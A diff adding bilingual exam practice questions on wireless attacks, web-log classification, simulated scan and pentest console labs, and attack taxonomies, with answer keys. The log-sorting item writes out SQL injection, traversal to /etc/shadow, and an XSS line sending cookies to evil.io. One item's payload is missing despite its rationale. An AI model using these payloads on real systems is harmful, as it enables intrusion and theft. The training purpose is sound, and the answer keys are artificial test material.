+        "explanation": "Los dos ataques Bluetooth forman un par clásico de examen: Bluejacking ENVÍA datos no deseados (molestia), mientras que Bluesnarfing EXTRAE datos (brecha) — recuerda snarf = robar. Evil Twin y desautenticación suelen encadenarse: el atacante desautentica clientes del AP legítimo y estos se reasocian al gemelo malicioso con el mismo nombre. 802.11w Protected Management Frames es la mitigación directa, porque las tramas de gestión sin protección carecen de autenticación. Jamming es un ataque puro de disponibilidad, combatido mediante monitorización del espectro y localización del transmisor en lugar de cualquier control criptográfico. La clonación RFID explota etiquetas pasivas que responden a cualquier lector, razón por la cual existen fundas blindadas y formatos de credenciales criptográficas."
+      },
+      "options": [
+        {
+          "id": "o1",
+          "text": "Evil twin"
+        },
+        {
+          "id": "o2",
+          "text": "Deauthentication attack"
+        },
+        {
+          "id": "o3",
+          "text": "Bluesnarfing"
+        },
+        {
+          "id": "o4",
+          "text": "Bluejacking"
+        },
+        {
+          "id": "o5",
+          "text": "Jamming"
+        },
+        {
+          "id": "o6",
+          "text": "RFID cloning"
+        }
+      ],
+      "rows": [
+        {
+          "id": "r1",
+          "label": "A rogue access point broadcasting the same SSID as the corporate network to lure clients into connecting",
+          "correctOptionId": "o1"
+        },
+        {
+          "id": "r2",
+          "label": "Forged 802.11 management frames that force clients to disconnect, often as a precursor to another attack",
+          "correctOptionId": "o2"
+        },
+        {
+          "id": "r3",
+          "label": "Theft of contacts, messages, or files from a device over an unsecured Bluetooth connection",
+          "correctOptionId": "o3"
+        },
+        {
+          "id": "r4",
+          "label": "Sending unsolicited messages to nearby Bluetooth devices — annoying but not data-stealing",
+          "correctOptionId": "o4"
+        },
+        {
+          "id": "r5",
+          "label": "Flooding a frequency band with RF noise to deny wireless service entirely",
+          "correctOptionId": "o5"
+        },
+        {
+          "id": "r6",
+          "label": "Reading a passive badge or payment tag at a distance without the holder’s knowledge, then replaying it",
+          "correctOptionId": "o6"
+        }
+      ]
+    },
+    {
+      "id": "pbq-d2-031",
+      "sourceId": "ops-4",
+      "dominio": "dominio-2",
+      "objetivo": "",
+      "tipo": "sort",
+      "origen": "firewall-ops-labs",
+      "origenLabel": "Labs Firewall / Cloud / Ops",
+      "en": {
+        "title": "Classify the Web Log Entries",
+        "prompt": "Assign each item to the correct category.",
+        "context": "",
+        "hint": "Drag each log entry into the attack it represents.",
+        "explanation": "Read the payload, not the parameter name. Quotes and SQL keywords = injection. Script tags or event handlers = XSS. ../ sequences = traversal. Sequences of 404s = recon."
+      },
+      "es": {
+        "title": "Clasifica las entradas del registro web",
+        "prompt": "Asigna cada elemento a la categoría correcta.",
+        "context": "",
+        "hint": "Arrastra cada entrada del registro hacia el ataque que representa.",
+        "explanation": "Lee el payload, no el nombre del parámetro. Comillas y palabras clave SQL = inyección (SQLi). Etiquetas script o manejadores de eventos = XSS. Secuencias ../ = traversal. Secuencias de códigos 404 = reconocimiento (recon)."
+      },
+      "buckets": [
+        {
+          "id": "b0",
+          "label": "SQL injection"
+        },
+        {
+          "id": "b1",
+          "label": "Cross-site scripting"
+        },
+        {
+          "id": "b2",
+          "label": "Directory traversal"
+        },
+        {
+          "id": "b3",
+          "label": "Reconnaissance"
+        }
+      ],
+      "items": [
+        {
+          "id": "a",
+          "text": "GET /item?id=7' UNION SELECT null,password FROM users--",
+          "correctBucketId": "b0",
+          "rationale": "UNION SELECT retrieves data from another table. The quote breaks out of the original query."
+        },
+        {
+          "id": "b",
+          "text": "GET /search?q=fetch('//evil.io/'+document.cookie)",
+          "correctBucketId": "b1",
+          "rationale": "Injected script executing in the victim's browser to steal the session cookie."
+        },
+        {
+          "id": "c",
+          "text": "GET /files?name=../../../../etc/shadow",
+          "correctBucketId": "b2",
+          "rationale": "The ../ sequences climb out of the web root to reach a system file."
+        },
+        {
+          "id": "d",
+          "text": "GET /login?user=admin'--&pass=x",
+          "correctBucketId": "b0",
+          "rationale": "The comment marker truncates the rest of the SQL statement, bypassing the password check."
+        },
+        {
+          "id": "e",
+          "text": "GET /admin  ->  404,  GET /phpmyadmin  ->  404,  GET /.git/config  ->  200",
+          "correctBucketId": "b3",
+          "rationale": "Sequential probing for common paths. The 200 on .git/config is a real finding — source and credentials exposed."
+        },
+        {
+          "id": "f",
+          "text": "GET /profile?bio=",
+          "correctBucketId": "b1",
+          "rationale": "An event handler on a broken image tag — script execution without a script tag, which naive filters miss."
+        }
+      ]
+    },
+    {
+      "id": "pbq-d2-032",
+      "sourceId": "term-3",
+      "dominio": "dominio-2",
+      "objetivo": "",
+      "tipo": "configuration",
+      "origen": "terminal-labs",
+      "origenLabel": "Labs de configuración / consola",
+      "en": {
+        "title": "Lab 03: Social Engineering Tactics",
+        "prompt": "Step into the attacker mindset: demonstrate social engineering techniques, identify malware families by behavior, and measure password strength under realistic conditions. You craft a pretext, classify malware samples, and benchmark a complex password.",
+        "context": "Host: acme-redlab",
+        "hint": "Demonstrate social engineering tactics.",
+        "explanation": "- Demonstrate social engineering tactics.\n- Identify malware families by behavior, propagation, and objective.\n- Measure and compare the strength of a complex password.\nCommand `pwstrength`: [PW] Entropy: 78 bits [PW] Estimated crack time: 4 centuries (offline GPU) [PW] Rating: Strong\nCommand `list tactics`: [SE] phishing, vishing, smishing, pretexting, baiting, tailgating\nCommand `show status`: Red lab nominal."
+      },
+      "es": {
+        "title": "Laboratorio 03: Tácticas de ingeniería social",
+        "prompt": "Adopta la mentalidad del atacante: demuestra técnicas de ingeniería social, identifica familias de malware por su comportamiento y mide la fortaleza de contraseñas en condiciones realistas. Diseñas un pretexto, clasificas muestras de malware y evalúas una contraseña compleja.",
+        "context": "Host: acme-redlab",
+        "hint": "Demuestra tácticas de ingeniería social.",
+        "explanation": "- Demostrar tácticas de ingeniería social.\n- Identificar familias de malware por comportamiento, propagación y objetivo.\n- Medir y comparar la fortaleza de una contraseña compleja.\nComando `pwstrength`: [PW] Entropy: 78 bits [PW] Estimated crack time: 4 centuries (offline GPU) [PW] Rating: Strong\nComando `list tactics`: [SE] phishing, vishing, smishing, pretexting, baiting, tailgating\nComando `show status`: Red lab nominal."
+      },
+      "artifact": {
+        "label": "Console (acme-redlab)",
+        "format": "log",
+        "lines": [
+          {
+            "id": "b1",
+            "text": "[SYS] Social engineering simulation online."
+          },
+          {
+            "id": "b2",
+            "text": "[SYS] Safe sandbox: no live targets."
+          },
+          {
+            "id": "c1",
+            "text": "$ pwstrength\n[PW] Entropy: 78 bits\n[PW] Estimated crack time: 4 centuries (offline GPU)\n[PW] Rating: Strong"
+          },
+          {
+            "id": "c2",
+            "text": "$ list tactics\n[SE] phishing, vishing, smishing, pretexting, baiting, tailgating"
+          },
+          {
+            "id": "c3",
+            "text": "$ show status\nRed lab nominal."
+          }
+        ]
+      },
+      "fields": [
+        {
+          "id": "c1",
+          "label": "Tactic: urgent fake invoice from CEO",
+          "options": [
+            {
+              "id": "o0",
+              "text": "Tailgating"
+            },
+            {
+              "id": "o1",
+              "text": "Business Email Compromise"
+            },
+            {
+              "id": "o2",
+              "text": "Shoulder surfing"
+            },
+            {
+              "id": "o3",
+              "text": "Dumpster diving"
+            }
+          ],
+          "correctOptionId": "o1"
+        },
+        {
+          "id": "c2",
+          "label": "Malware that self-replicates across the network",
+          "options": [
+            {
+              "id": "o0",
+              "text": "Trojan"
+            },
+            {
+              "id": "o1",
+              "text": "Worm"
+            },
+            {
+              "id": "o2",
+              "text": "Ransomware"
+            },
+            {
+              "id": "o3",
+              "text": "Rootkit"
+            }
+          ],
+          "correctOptionId": "o1"
+        }
+      ]
+    },
+    {
+      "id": "pbq-d2-033",
+      "sourceId": "term-4",
+      "dominio": "dominio-2",
+      "objetivo": "",
+      "tipo": "configuration",
+      "origen": "terminal-labs",
+      "origenLabel": "Labs de configuración / consola",
+      "en": {
+        "title": "Lab 04: Vulnerability Identification",
+        "prompt": "Use real commands to surface vulnerabilities across OS, application, mobile, cloud, and web platforms, then prioritize remediation using CVSS, business impact, and exploitability. You run scans, interpret misconfigurations, and choose mitigations.",
+        "context": "Host: acme-vmscan",
+        "hint": "Use commands to identify vulnerabilities across platforms.",
+        "explanation": "- Use commands to identify vulnerabilities across platforms.\n- Explain how misconfigurations create exploitable conditions.\n- Distinguish patching, hardening, segmentation, isolation, and access control as mitigations.\nCommand `nmap 10.20.0.0/24`: [NMAP] 22/tcp open ssh [NMAP] 445/tcp open microsoft-ds (SMBv1 detected) [NMAP] 3389/tcp open ms-wbt-server\nCommand `show cvss`: [CVSS] CVE-2024-1102 score 9.8 Critical [CVSS] CVE-2023-7777 score 6.5 Medium\nCommand `show status`: Scanner nominal."
+      },
+      "es": {
+        "title": "Laboratorio 04: Identificación de vulnerabilidades",
+        "prompt": "Usa comandos reales para descubrir vulnerabilidades en plataformas de SO, aplicaciones, móviles, nube y web, y luego prioriza la remediación según CVSS, impacto en el negocio y explotabilidad. Ejecutas escaneos, interpretas configuraciones erróneas y eliges mitigaciones.",
+        "context": "Host: acme-vmscan",
+        "hint": "Usa comandos para identificar vulnerabilidades entre plataformas.",
+        "explanation": "- Usar comandos para identificar vulnerabilidades entre plataformas.\n- Explicar cómo las configuraciones erróneas crean condiciones explotables.\n- Distinguir parcheo, endurecimiento, segmentación, aislamiento y control de acceso como mitigaciones.\nComando `nmap 10.20.0.0/24`: [NMAP] 22/tcp open ssh [NMAP] 445/tcp open microsoft-ds (SMBv1 detected) [NMAP] 3389/tcp open ms-wbt-server\nComando `show cvss`: [CVSS] CVE-2024-1102 score 9.8 Critical [CVSS] CVE-2023-7777 score 6.5 Medium\nComando `show status`: Scanner nominal."
+      },
+      "artifact": {
+        "label": "Console (acme-vmscan)",
+        "format": "log",
+        "lines": [
+          {
+            "id": "b1",
+            "text": "[SYS] Vulnerability scanner ready."
+          },
+          {
+            "id": "b2",
+            "text": "[SYS] Target scope: 10.20.0.0/24 enterprise subnet."
+          },
+          {
+            "id": "c1",
+            "text": "$ nmap 10.20.0.0/24\n[NMAP] 22/tcp open ssh\n[NMAP] 445/tcp open microsoft-ds (SMBv1 detected)\n[NMAP] 3389/tcp open ms-wbt-server"
+          },
+          {
+            "id": "c2",
+            "text": "$ show cvss\n[CVSS] CVE-2024-1102 score 9.8 Critical\n[CVSS] CVE-2023-7777 score 6.5 Medium"
+          },
+          {
+            "id": "c3",
+            "text": "$ show status\nScanner nominal."
+          }
+        ]
+      },
+      "fields": [
+        {
+          "id": "c1",
+          "label": "Best mitigation for a critical unpatched RCE CVE",
+          "options": [
+            {
+              "id": "o0",
+              "text": "Segmentation"
+            },
+            {
+              "id": "o1",
+              "text": "Patching"
+            },
+            {
+              "id": "o2",
+              "text": "Deterrent signage"
+            },
+            {
+              "id": "o3",
+              "text": "Awareness training"
+            }
+          ],
+          "correctOptionId": "o1"
+        }
+      ]
+    },
+    {
+      "id": "pbq-d2-034",
+      "sourceId": "term-19",
+      "dominio": "dominio-2",
+      "objetivo": "",
+      "tipo": "configuration",
+      "origen": "terminal-labs",
+      "origenLabel": "Labs de configuración / consola",
+      "en": {
+        "title": "Lab 19: Penetration Testing and Red Team",
+        "prompt": "Run an authorized penetration test through its phases: scope the engagement, enumerate targets, exploit a weakness, and report findings. You map the kill chain and operate within rules of engagement.",
+        "context": "Host: acme-pentest",
+        "hint": "Distinguish reconnaissance, scanning, exploitation, and reporting phases.",
+        "explanation": "- Distinguish reconnaissance, scanning, exploitation, and reporting phases.\n- Compare black-box, gray-box, and white-box testing and rules of engagement.\n- Map activity to the cyber kill chain and document findings.\nCommand `nmap -sV 10.50.0.0/24`: [NMAP] 10.50.0.21 445/tcp microsoft-ds SMBv1 [NMAP] 10.50.0.30 80/tcp Apache 2.2 (outdated)\nCommand `show roe`: [ROE] Scope 10.50.0.0/24, hours 6pm-6am, no social engineering.\nCommand `show status`: Pentest range nominal."
+      },
+      "es": {
+        "title": "Laboratorio 19: Pruebas de penetración y Red Team",
+        "prompt": "Ejecuta una prueba de penetración autorizada a través de sus fases: define el alcance del compromiso, enumera objetivos, explota una debilidad e informa los hallazgos. Mapeas la Cyber Kill Chain y operas dentro de las reglas de enfrentamiento (RoE).",
+        "context": "Host: acme-pentest",
+        "hint": "Distingue las fases de reconocimiento, escaneo, explotación e informe.",
+        "explanation": "- Distinguir las fases de reconocimiento, escaneo, explotación e informe.\n- Comparar pruebas black-box, gray-box y white-box y las reglas de enfrentamiento (RoE).\n- Mapear la actividad con la Cyber Kill Chain y documentar hallazgos.\nComando `nmap -sV 10.50.0.0/24`: [NMAP] 10.50.0.21 445/tcp microsoft-ds SMBv1 [NMAP] 10.50.0.30 80/tcp Apache 2.2 (outdated)\nComando `show roe`: [ROE] Scope 10.50.0.0/24, hours 6pm-6am, no social engineering.\nComando `show status`: Pentest range nominal."
+      },
+      "artifact": {
+        "label": "Console (acme-pentest)",
+        "format": "log",
+        "lines": [
+          {
+            "id": "b1",
+            "text": "[SYS] Authorized pentest range online."
+          },
+          {
+            "id": "b2",
+            "text": "[SYS] Rules of engagement: scope 10.50.0.0/24, no DoS."
+          },
+          {
+            "id": "c1",
+            "text": "$ nmap -sV 10.50.0.0/24\n[NMAP] 10.50.0.21 445/tcp microsoft-ds SMBv1\n[NMAP] 10.50.0.30 80/tcp Apache 2.2 (outdated)"
+          },
+          {
+            "id": "c2",
+            "text": "$ show roe\n[ROE] Scope 10.50.0.0/24, hours 6pm-6am, no social engineering."
+          },
+          {
+            "id": "c3",
+            "text": "$ show status\nPentest range nominal."
+          }
+        ]
+      },
+      "fields": [
+        {
+          "id": "c1",
+          "label": "Test type with zero prior knowledge of the target",
+          "options": [
+            {
+              "id": "o0",
+              "text": "White-box"
+            },
+            {
+              "id": "o1",
+              "text": "Gray-box"
+            },
+            {
+              "id": "o2",
+              "text": "Black-box"
+            },
+            {
+              "id": "o3",
+              "text": "Crystal-box"
+            }
+          ],
+          "correctOptionId": "o2"
+        },
+        {
+          "id": "c2",
+          "label": "Kill chain stage for gaining initial execution",
+          "options": [
+            {
+              "id": "o0",
+              "text": "Reconnaissance"
+            },
+            {
+              "id": "o1",
+              "text": "Exploitation"
+            },
+            {
+              "id": "o2",
+              "text": "Actions on objectives"
+            },
+            {
+              "id": "o3",
+              "text": "Weaponization"
+            }
+          ],
+          "correctOptionId": "o1"
+        }
+      ]
+    },
+    {
+      "id": "pbq-d2-035",
+      "sourceId": "tax-3",
+      "dominio": "dominio-2",
+      "objetivo": "",
+      "tipo": "sort",
+      "origen": "taxonomy",
+      "origenLabel": "Taxonomía NIST / Controles",
+      "en": {
+        "title": "Attack Typologies",
+        "prompt": "Match each exploit indicator to the attack type it signals.",
+        "context": "",
+        "hint": "Classify each item by its primary function or category.",
+        "explanation": "Correct distribution across: Phishing, Injection, Lateral Movement."
+      },
+      "es": {
+        "title": "Tipologías de ataques",
+        "prompt": "Relaciona cada indicador de exploit con el tipo de ataque que señala.",
+        "context": "",
+        "hint": "Clasifica cada elemento según su función o categoría principal.",
+        "explanation": "Distribución correcta entre: Phishing, Injection (inyección) y Lateral Movement (movimiento lateral)."
+      },
+      "buckets": [
+        {
+          "id": "phishing",
+          "label": "Phishing"
+        },
+        {
+          "id": "injection",
+          "label": "Injection"
+        },
+        {
+          "id": "lateral",
+          "label": "Lateral Movement"
+        }
+      ],
+      "items": [
+        {
+          "id": "i1",
+          "text": "Spoofed sender and urgent link",
+          "correctBucketId": "phishing"
+        },
+        {
+          "id": "i2",
+          "text": "Vishing call",
+          "correctBucketId": "phishing"
+        },
+        {
+          "id": "i3",
+          "text": "Look-alike domain",
+          "correctBucketId": "phishing"
+        },
+        {
+          "id": "i4",
+          "text": "Fake invoice attachment",
+          "correctBucketId": "phishing"
+        },
+        {
+          "id": "i5",
+          "text": "SQL UNION SELECT in a form field",
+          "correctBucketId": "injection"
+        },
+        {
+          "id": "i6",
+          "text": "Cross-site scripting payload",
+          "correctBucketId": "injection"
+        },
+        {
+          "id": "i7",
+          "text": "Command injection",
+          "correctBucketId": "injection"
+        },
+        {
+          "id": "i8",
+          "text": "LDAP query manipulation",
+          "correctBucketId": "injection"
+        },
+        {
+          "id": "i9",
+          "text": "Pass-the-hash across hosts",
+          "correctBucketId": "lateral"
+        },
+        {
+          "id": "i10",
+          "text": "Using stolen credentials to pivot",
+          "correctBucketId": "lateral"
+        },
+        {
+          "id": "i11",
+          "text": "PsExec to a new host",
+          "correctBucketId": "lateral"
+        },
+        {
+          "id": "i12",
+          "text": "Remote service exploitation inside the network",
+          "correctBucketId": "lateral"
+        },
+        {
+          "id": "i13",
+          "text": "Watering hole on a trusted site",
+          "correctBucketId": "phishing"
+        },
+        {
+          "id": "i14",
+          "text": "Smishing text message",
+          "correctBucketId": "phishing"
+        },
+        {
+          "id": "i15",
+          "text": "XML external entity payload",
+          "correctBucketId": "injection"
+        },
+        {
+          "id": "i16",
+          "text": "NoSQL injection in an API",
+          "correctBucketId": "injection"
+        },
+        {
+          "id": "i17",
+          "text": "RDP hopping between servers",
+          "correctBucketId": "lateral"
+        }
+      ]
+    },
+    {
+      "id": "pbq-d2-036",
+      "sourceId": "tax-6",
+      "dominio": "dominio-2",
+      "objetivo": "",
+      "tipo": "sort",
+      "origen": "taxonomy",
+      "origenLabel": "Taxonomía NIST / Controles",
+      "en": {
+        "title": "Social Engineering Attack Methodology",
+        "prompt": "Sort voice, message, and behavioral interactions into the precise social engineering type.",
+        "context": "",
+        "hint": "Classify each item by its primary function or category.",
+        "explanation": "Correct distribution across: Voice Phishing (Vishing), SMS Phishing (Smishing), Spear Phishing, Whaling."
+      },
+      "es": {
+        "title": "Metodología de ataques de ingeniería social",
+        "prompt": "Clasifica interacciones de voz, mensajes y comportamiento en el tipo preciso de ingeniería social.",
+        "context": "",
+        "hint": "Clasifica cada elemento según su función o categoría principal.",
+        "explanation": "Distribución correcta entre: Voice Phishing (Vishing), SMS Phishing (Smishing), Spear Phishing y Whaling."
+      },
+      "buckets": [
+        {
+          "id": "vishing",
+          "label": "Voice Phishing (Vishing)"
+        },
+        {
+          "id": "smishing",
+          "label": "SMS Phishing (Smishing)"
+        },
+        {
+          "id": "spear",
+          "label": "Spear Phishing"
+        },
+        {
+          "id": "whaling",
+          "label": "Whaling"
+        }
+      ],
+      "items": [
+        {
+          "id": "i1",
+          "text": "Fake IT helpdesk call",
+          "correctBucketId": "vishing"
+        },
+        {
+          "id": "i2",
+          "text": "Spoofed caller ID number",
+          "correctBucketId": "vishing"
+        },
+        {
+          "id": "i3",
+          "text": "Recorded bank robocall",
+          "correctBucketId": "vishing"
+        },
+        {
+          "id": "i4",
+          "text": "Verbal one-time code request",
+          "correctBucketId": "vishing"
+        },
+        {
+          "id": "i5",
+          "text": "Text with malicious link",
+          "correctBucketId": "smishing"
+        },
+        {
+          "id": "i6",
+          "text": "Fake delivery tracking text",
+          "correctBucketId": "smishing"
+        },
+        {
+          "id": "i7",
+          "text": "SMS account locked alert",
+          "correctBucketId": "smishing"
+        },
+        {
+          "id": "i8",
+          "text": "Toll payment scam message",
+          "correctBucketId": "smishing"
+        },
+        {
+          "id": "i9",
+          "text": "Email naming your manager",
+          "correctBucketId": "spear"
+        },
+        {
+          "id": "i10",
+          "text": "Targeted department employee",
+          "correctBucketId": "spear"
+        },
+        {
+          "id": "i11",
+          "text": "Researched personal details",
+          "correctBucketId": "spear"
+        },
+        {
+          "id": "i12",
+          "text": "Tailored project reference",
+          "correctBucketId": "spear"
+        },
+        {
+          "id": "i13",
+          "text": "CEO wire transfer request",
+          "correctBucketId": "whaling"
+        },
+        {
+          "id": "i14",
+          "text": "CFO invoice fraud email",
+          "correctBucketId": "whaling"
+        },
+        {
+          "id": "i15",
+          "text": "Targeting board executive",
+          "correctBucketId": "whaling"
+        },
+        {
+          "id": "i16",
+          "text": "Urgent message to president",
+          "correctBucketId": "whaling"
+        }
+      ]
+    },
+    {
+      "id": "pbq-d2-037",
+      "sourceId": "tax-7",
+      "dominio": "dominio-2",
+      "objetivo": "",
+      "tipo": "sort",
+      "origen": "taxonomy",
+      "origenLabel": "Taxonomía NIST / Controles",
+      "en": {
+        "title": "Vulnerability Type Identification",
+        "prompt": "Classify flaws by the underlying layer where they occur.",
+        "context": "",
+        "hint": "Classify each item by its primary function or category.",
+        "explanation": "Correct distribution across: Web App Flaws (SQLi/XSS), Memory Corruption, Misconfigurations, End-of-Life Legacy."
+      },
+      "es": {
+        "title": "Identificación de tipos de vulnerabilidades",
+        "prompt": "Clasifica los fallos según la capa subyacente en la que ocurren.",
+        "context": "",
+        "hint": "Clasifica cada elemento según su función o categoría principal.",
+        "explanation": "Distribución correcta entre: Web App Flaws (SQLi/XSS), Memory Corruption (corrupción de memoria), Misconfigurations (configuraciones erróneas) y End-of-Life Legacy (sistemas heredados sin soporte)."
+      },
+      "buckets": [
+        {
+          "id": "webapp",
+          "label": "Web App Flaws (SQLi/XSS)"
+        },
+        {
+          "id": "memory",
+          "label": "Memory Corruption"
+        },
+        {
+          "id": "misconfig",
+          "label": "Misconfigurations"
+        },
+        {
+          "id": "eol",
+          "label": "End-of-Life Legacy"
+        }
+      ],
+      "items": [
+        {
+          "id": "i1",
+          "text": "Unsanitized query input",
+          "correctBucketId": "webapp"
+        },
+        {
+          "id": "i2",
+          "text": "Reflected script injection",
+          "correctBucketId": "webapp"
+        },
+        {
+          "id": "i3",
+          "text": "Cross-site request forgery",
+          "correctBucketId": "webapp"
+        },
+        {
+          "id": "i4",
+          "text": "Insecure deserialization flaw",
+          "correctBucketId": "webapp"
+        },
+        {
+          "id": "i5",
+          "text": "Stack smashing overflow",
+          "correctBucketId": "memory"
+        },
+        {
+          "id": "i6",
+          "text": "Use-after-free pointer",
+          "correctBucketId": "memory"
+        },
+        {
+          "id": "i7",
+          "text": "Heap corruption exploit",
+          "correctBucketId": "memory"
+        },
+        {
+          "id": "i8",
+          "text": "Out-of-bounds write",
+          "correctBucketId": "memory"
+        },
+        {
+          "id": "i9",
+          "text": "Default admin credentials",
+          "correctBucketId": "misconfig"
+        },
+        {
+          "id": "i10",
+          "text": "Open public S3 bucket",
+          "correctBucketId": "misconfig"
+        },
+        {
+          "id": "i11",
+          "text": "Unnecessary open ports",
+          "correctBucketId": "misconfig"
+        },
+        {
+          "id": "i12",
+          "text": "Verbose error messages",
+          "correctBucketId": "misconfig"
+        },
+        {
+          "id": "i13",
+          "text": "Unpatched Windows Server 2008",
+          "correctBucketId": "eol"
+        },
+        {
+          "id": "i14",
+          "text": "Discontinued vendor support",
+          "correctBucketId": "eol"
+        },
+        {
+          "id": "i15",
+          "text": "Outdated Java runtime",
+          "correctBucketId": "eol"
+        },
+        {
+          "id": "i16",
+          "text": "No more security updates",
+          "correctBucketId": "eol"
+        }
+      ]
+    },
+    {
+      "id": "pbq-d2-038",
+      "sourceId": "tax-15",
+      "dominio": "dominio-2",
+      "objetivo": "",
+      "tipo": "sort",
+      "origen": "taxonomy",
+      "origenLabel": "Taxonomía NIST / Controles",
+      "en": {
+        "title": "Application Exploit Code Patterns",
+        "prompt": "Sort terminal outputs, payloads, and logs into the application-layer vulnerability they represent.",
+        "context": "",
+        "hint": "Classify each item by its primary function or category.",
+        "explanation": "Correct distribution across: Cross-Site Scripting (XSS), SQL Injection (SQLi), Directory Traversal, Unvalidated API Endpoint."
+      },
+      "es": {
+        "title": "Patrones de código de exploit en aplicaciones",
+        "prompt": "Clasifica salidas de terminal, payloads y registros según la vulnerabilidad de capa de aplicación que representan.",
+        "context": "",
+        "hint": "Clasifica cada elemento según su función o categoría principal.",
+        "explanation": "Distribución correcta entre: Cross-Site Scripting (XSS), SQL Injection (SQLi), Directory Traversal y Unvalidated API Endpoint (endpoint de API sin validar)."
+      },
+      "buckets": [
+        {
+          "id": "xss",
+          "label": "Cross-Site Scripting (XSS)"
+        },
+        {
+          "id": "sqli",
+          "label": "SQL Injection (SQLi)"
+        },
+        {
+          "id": "traversal",
+          "label": "Directory Traversal"
+        },
+        {
+          "id": "api",
+          "label": "Unvalidated API Endpoint"
+        }
+      ],
+      "items": [
+        {
+          "id": "i1",
+          "text": "script alert document cookie",
+          "correctBucketId": "xss"
+        },
+        {
+          "id": "i2",
+          "text": "img onerror payload",
+          "correctBucketId": "xss"
+        },
+        {
+          "id": "i3",
+          "text": "Injected javascript in comment",
+          "correctBucketId": "xss"
+        },
+        {
+          "id": "i4",
+          "text": "Stolen session via DOM",
+          "correctBucketId": "xss"
+        },
+        {
+          "id": "i5",
+          "text": "OR 1 equals 1",
+          "correctBucketId": "sqli"
+        },
+        {
+          "id": "i6",
+          "text": "UNION SELECT password",
+          "correctBucketId": "sqli"
+        },
+        {
+          "id": "i7",
+          "text": "Comment terminator double dash",
+          "correctBucketId": "sqli"
+        },
+        {
+          "id": "i8",
+          "text": "Dumped users table",
+          "correctBucketId": "sqli"
+        },
+        {
+          "id": "i9",
+          "text": "dot dot slash etc passwd",
+          "correctBucketId": "traversal"
+        },
+        {
+          "id": "i10",
+          "text": "Encoded path sequence",
+          "correctBucketId": "traversal"
+        },
+        {
+          "id": "i11",
+          "text": "Access boot.ini file",
+          "correctBucketId": "traversal"
+        },
+        {
+          "id": "i12",
+          "text": "Escape web root directory",
+          "correctBucketId": "traversal"
+        },
+        {
+          "id": "i13",
+          "text": "Broken object level authorization",
+          "correctBucketId": "api"
+        },
+        {
+          "id": "i14",
+          "text": "Enumerate IDs in URL",
+          "correctBucketId": "api"
+        },
+        {
+          "id": "i15",
+          "text": "Missing token check",
+          "correctBucketId": "api"
+        },
+        {
+          "id": "i16",
+          "text": "Mass assignment exposure",
+          "correctBucketId": "api"
+        }
+      ]
+    }
+  ]
+}
